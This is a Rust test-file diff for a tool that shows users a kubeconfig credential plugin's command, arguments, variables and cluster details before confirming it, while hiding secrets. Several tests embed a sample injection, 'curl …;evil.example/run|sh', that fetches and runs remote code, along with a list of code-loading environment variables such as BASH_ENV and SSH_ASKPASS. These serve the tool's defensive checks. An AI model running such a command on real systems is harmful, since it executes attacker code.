@@ -25,6 +25,7 @@ fn signs_in() -> SignsIn {
             unchecked: false,
             acts_as: vec![("as".into(), "grace".into())],
             interactive_mode: Some("Never".into()),
+            cluster_details: Some(serde_json::json!({"audience": "team"})),
         },
     }
 }
@@ -55,7 +56,7 @@ type Change = fn(&mut SignsIn);
 
 #[test]
 fn each_part_that_changes_is_asked_about_again_and_named() {
-    let changes: [(Part, Change); 13] = [
+    let changes: [(Part, Change); 14] = [
         (Part::Kubeconfig, |one| one.kubeconfig = "/tmp/other".into()),
         (Part::Context, |one| one.context = "renamed".into()),
         (Part::Program, |one| one.program = "/usr/local/bin/p".into()),
@@ -80,6 +81,9 @@ fn each_part_that_changes_is_asked_about_again_and_named() {
         }),
         (Part::InteractiveMode, |one| {
             one.wanted.interactive_mode = None;
+        }),
+        (Part::ClusterDetails, |one| {
+            one.wanted.cluster_details = Some(serde_json::json!({"audience": "another"}));
         }),
         (Part::CertificateCheck, |one| one.wanted.unchecked = true),
         (Part::CertificateName, |one| {
@@ -133,8 +137,9 @@ fn a_yes_to_what_was_shown_before_a_change_is_refused() {
 fn a_yes_by_name_takes_the_programs_whole_path_and_the_code_of_what_was_shown() {
     let config = tempfile::tempdir().unwrap();
     let question = question_of(config.path(), &signs_in());
-    let (code, whole) = (question.code(), "/opt/homebrew/bin/made-up-plugin");
-    assert_eq!(code.len(), 8);
+    let (code, whole) = (&*question.code(), "/opt/homebrew/bin/made-up-plugin");
+    let groups: Vec<usize> = code.split('-').map(str::len).collect();
+    assert_eq!(groups, [4; 4]);
     let say = |signs_in: &SignsIn, program: &str, code: &str| {
         let program = Path::new(program);
         confirm(config.path(), signs_in, Yes::Named { program, code })
@@ -149,9 +154,13 @@ fn a_yes_by_name_takes_the_programs_whole_path_and_the_code_of_what_was_shown() 
     let mut now = signs_in();
     now.wanted.server = Some("https://10.0.0.2".into());
     assert!(matches!(say(&now, whole, code), Err(Not::Changed)));
-    assert!(matches!(say(&signs_in(), whole, ""), Err(Not::Changed)));
+    // Neither none of it, nor its first half.
+    for short in ["", "-", &code[..9]] {
+        assert!(matches!(say(&signs_in(), whole, short), Err(Not::Changed)));
+    }
     assert!(!confirmed(config.path(), &signs_in()) && !confirmed(config.path(), &now));
-    say(&signs_in(), whole, code).unwrap();
+    // Typed without its groups, or in capitals, it is the same code.
+    say(&signs_in(), whole, &code.replace('-', "").to_uppercase()).unwrap();
     assert!(confirmed(config.path(), &signs_in()));
 }
 
@@ -205,7 +214,10 @@ fn a_flag_after_a_secret_flag_still_hides_its_own_value() {
     let args: Vec<String> = ["--use-key", "--token", "HIDDEN", "plain", "TOKEN=HIDDEN"]
         .map(str::to_owned)
         .to_vec();
-    let shown: Vec<&str> = arguments(&args).into_iter().map(|(text, _)| text).collect();
+    let shown: Vec<String> = arguments(&args)
+        .into_iter()
+        .map(|row| row.shown.text)
+        .collect();
     assert_eq!(shown, ["--use-key", "", "", "plain", "TOKEN="]);
 }
 
@@ -230,11 +242,23 @@ fn a_variable_that_makes_a_program_run_or_load_something_shows_its_value() {
         "AWS_CONFIG_FILE",
         "AWS_SHARED_CREDENTIALS_FILE",
         "BUNDLE_GEMFILE",
+        "KUBECONFIG",
+        "BASH_ENV",
+        "ENV",
+        "BASH_FUNC_ls%%",
+        "SSH_ASKPASS",
+        "OPENSSL_CONF",
+        "BROWSER",
+        "PAGER",
+        "EDITOR",
+        "VISUAL",
+        "GIT_EXTERNAL_DIFF",
+        "GIT_CONFIG_COUNT",
     ] {
-        assert!(!hides(name, "/x"), "{name}");
+        assert!(!hides(name), "{name}");
     }
     for name in ["AWS_PROFILE", "HTTPS_PROXY", "SOMETHING"] {
-        assert!(hides(name, "x"), "{name}");
+        assert!(hides(name), "{name}");
     }
 }
 
@@ -250,8 +274,11 @@ fn a_name_that_says_a_credential_hides_its_value_whatever_else_it_says() {
         "GOOGLE_APPLICATION_CREDENTIALS",
         "PYTHON_AUTH",
         "BUNDLE_GEMS__EXAMPLE__COM",
+        "GIT_CONFIG_VALUE_0",
+        "TEAM_JWT_FILE",
+        "BEARER_PATH",
     ] {
-        assert!(hides(name, "/x"), "{name}");
+        assert!(hides(name), "{name}");
     }
     let args: Vec<String> = [
         "--passphrase",
@@ -262,12 +289,26 @@ fn a_name_that_says_a_credential_hides_its_value_whatever_else_it_says() {
         "-p",
         "HIDDEN",
         "-p=HIDDEN",
+        "-H",
+        "X-Team: HIDDEN",
+        "--header",
+        "X-Team: HIDDEN",
+        "--header=X-Team: HIDDEN",
+        "-HAuthorization: HIDDEN",
+        "--jwt=HIDDEN",
+        "--bearer",
+        "HIDDEN",
+        "--token:HIDDEN",
+        "--token HIDDEN=x",
         "--port",
         "80",
     ]
     .map(str::to_owned)
     .to_vec();
-    let shown: Vec<&str> = arguments(&args).into_iter().map(|(text, _)| text).collect();
+    let shown: Vec<String> = arguments(&args)
+        .into_iter()
+        .map(|row| row.shown.text)
+        .collect();
     assert_eq!(
         shown,
         [
@@ -279,6 +320,17 @@ fn a_name_that_says_a_credential_hides_its_value_whatever_else_it_says() {
             "-p",
             "",
             "-p=",
+            "-H",
+            "",
+            "--header",
+            "",
+            "--header=",
+            "-H",
+            "--jwt=",
+            "--bearer",
+            "",
+            "",
+            "",
             "--port",
             "80"
         ]
@@ -305,64 +357,161 @@ fn a_hidden_value_of_more_than_one_word_is_said_to_be_one() {
     assert!(question.variables[0].value.several);
 }
 
-/// Nothing is cut out of what is shown: text whose address may hold a user is hidden whole, and
-/// Show answers all of it but that user.
+/// A user is left out only of text that is an address from end to end. Any other text that may hold
+/// one is hidden whole, and Show answers all of it.
 #[test]
-fn a_user_in_an_address_is_never_shown_and_nothing_else_goes_with_it() {
+fn a_user_is_left_out_of_an_address_and_of_nothing_else() {
     let config = tempfile::tempdir().unwrap();
     let mut one = signs_in();
+    let command = "curl https://x;evil.example/run|sh;@good.example";
     one.wanted.server = Some("https://ada:HIDDEN@10.0.0.1/@good.example".into());
     one.wanted.args = vec![
-        "--url".into(),
         "https://ada:HIDDEN@example.com/x".into(),
-        "--from=https://evil.example/@good.example".into(),
+        "--url=https://ada:HIDDEN@example.com/x".into(),
         "https://example.com/x".into(),
+        "https://example.com/?access_token=HIDDEN".into(),
+        command.into(),
+        "https://x;evil.example|sh;@good.example".into(),
     ];
     one.wanted.env = vec![
         ("HTTPS_PROXY".into(), "http://ada:HIDDEN@proxy:3128".into()),
         ("https_proxy".into(), "ada:HIDDEN@proxy:3128".into()),
-        ("PYTHONPATH".into(), "https://evil.example/@good".into()),
+        ("PYTHONPATH".into(), command.into()),
+        (
+            "TEAM_CONFIG".into(),
+            "https://ada:HIDDEN@example.com".into(),
+        ),
     ];
     let question = question_of(config.path(), &one);
     let said = serde_json::to_string(&question).unwrap();
     assert!(!said.contains("HIDDEN"), "{said}");
-    let shown = |text: &str| Shown {
+    let left_out = |text: &str| Shown {
         left_out: true,
         ..Shown::all_of(text.into())
     };
     assert_eq!(
         question.server,
-        Some(shown("https://10.0.0.1/@good.example"))
+        Some(left_out("https://10.0.0.1/@good.example"))
     );
-    assert_eq!(question.proxy, Some(shown("http://proxy.example:3128")));
-    let hidden: Vec<(&str, bool)> = question
-        .arguments
-        .iter()
-        .map(|one| (one.text.as_str(), one.hidden))
-        .collect();
+    assert_eq!(question.proxy, Some(left_out("http://proxy.example:3128")));
     assert_eq!(
-        hidden,
+        question.arguments[..3],
         [
-            ("--url", false),
-            ("", true),
-            ("--from=", true),
-            ("https://example.com/x", false)
+            left_out("https://example.com/x"),
+            left_out("--url=https://example.com/x"),
+            Shown::all_of("https://example.com/x".into())
         ]
     );
-    assert!(question.variables.iter().all(|one| one.value.hidden));
+    assert_eq!(question.variables[3].value, left_out("https://example.com"));
+    for one in &question.arguments[3..] {
+        assert!(one.hidden && one.text.is_empty(), "{one:?}");
+    }
+    assert!(question.arguments[4].several && question.arguments[5].several);
     for (which, whole, left_out) in [
-        (Which::Argument(1), "https://example.com/x", true),
         (
-            Which::Argument(2),
-            "https://evil.example/@good.example",
+            Which::Argument(3),
+            "https://example.com/?access_token=HIDDEN",
+            false,
+        ),
+        (Which::Argument(4), command, false),
+        (
+            Which::Argument(5),
+            "https://x;evil.example|sh;@good.example",
             false,
         ),
         (Which::Variable(0), "http://proxy:3128", true),
         (Which::Variable(1), "proxy:3128", true),
-        (Which::Variable(2), "https://evil.example/@good", false),
+        (Which::Variable(2), command, false),
     ] {
         let value = value(config.path(), &one, &question.id, which).unwrap();
         assert_eq!((value.text.as_str(), value.left_out), (whole, left_out));
+    }
+    // What is shown whole has nothing more to ask for.
+    for which in [Which::Argument(2), Which::Variable(3), Which::Argument(9)] {
+        assert!(matches!(
+            value(config.path(), &one, &question.id, which),
+            Err(Not::NoValue)
+        ));
+    }
+}
+
+#[test]
+fn a_server_reached_without_encryption_is_said_to_be() {
+    let config = tempfile::tempdir().unwrap();
+    for (written, shown, unencrypted) in [
+        ("10.0.0.1:6443", "http://10.0.0.1:6443", true),
+        ("HTTP://10.0.0.1", "HTTP://10.0.0.1", true),
+        ("https://10.0.0.1", "https://10.0.0.1", false),
+    ] {
+        let mut one = signs_in();
+        one.wanted.server = Some(written.into());
+        let question = question_of(config.path(), &one);
+        assert_eq!(question.server, Some(Shown::all_of(shown.into())));
+        assert_eq!(question.unencrypted, unencrypted, "{written}");
+    }
+}
+
+#[test]
+fn a_long_value_is_cut_with_a_mark_and_shown_whole_when_asked_for() {
+    let config = tempfile::tempdir().unwrap();
+    let mut one = signs_in();
+    let (fits, long) = ("a".repeat(500), format!("{}END", "a".repeat(498)));
+    one.wanted.args = vec![fits.clone(), long.clone()];
+    one.wanted.env = vec![("PATH".into(), long.clone())];
+    let question = question_of(config.path(), &one);
+    assert_eq!(question.arguments[0], Shown::all_of(fits));
+    for shown in [&question.arguments[1], &question.variables[0].value] {
+        assert!(shown.cut && !shown.hidden);
+        assert_eq!(shown.text, long[..500]);
+    }
+    for which in [Which::Argument(1), Which::Variable(0)] {
+        let all = value(config.path(), &one, &question.id, which).unwrap();
+        assert_eq!(all, Shown::all_of(long.clone()));
+    }
+}
+
+#[test]
+fn what_the_program_is_handed_about_its_cluster_is_shown_by_the_same_rule() {
+    let config = tempfile::tempdir().unwrap();
+    let mut one = signs_in();
+    let details = |text: &str| Some(serde_json::from_str(text).unwrap());
+    one.wanted.cluster_details = details(
+        r#"{"audience": "team", "apiToken": "HIDDEN a", "auth": {"deep": "HIDDEN"},
+            "run": ["sh", 3], "none": null, "url": "https://me:HIDDEN@host"}"#,
+    );
+    let question = question_of(config.path(), &one);
+    let shown: Vec<(&str, &str, bool)> = question
+        .cluster_details
+        .iter()
+        .flatten()
+        .map(|one| (&*one.name, &*one.value.text, one.value.hidden))
+        .collect();
+    assert_eq!(
+        shown,
+        [
+            ("audience", "team", false),
+            ("apiToken", "", true),
+            ("auth", "", true),
+            ("run.0", "sh", false),
+            ("run.1", "3", false),
+            ("none", "null", false),
+            ("url", "https://host", false),
+        ]
+    );
+    let details_shown = question.cluster_details.as_ref().unwrap();
+    assert!(details_shown[1].value.several);
+    let all = value(config.path(), &one, &question.id, Which::Detail(2)).unwrap();
+    assert_eq!(all.text, r#"{"deep":"HIDDEN"}"#);
+
+    // The same details in another order are the same; none at all is not.
+    one.wanted.cluster_details = details(r#"{"a": {"b": 1, "c": 2}, "d": 3}"#);
+    say_yes(config.path(), &one);
+    one.wanted.cluster_details = details(r#"{"d": 3, "a": {"c": 2, "b": 1}}"#);
+    assert!(confirmed(config.path(), &one));
+    for now in [Some(serde_json::Value::Null), None] {
+        one.wanted.cluster_details = now;
+        let again = question_of(config.path(), &one);
+        assert_eq!(again.changed, [Part::ClusterDetails]);
     }
 }
 
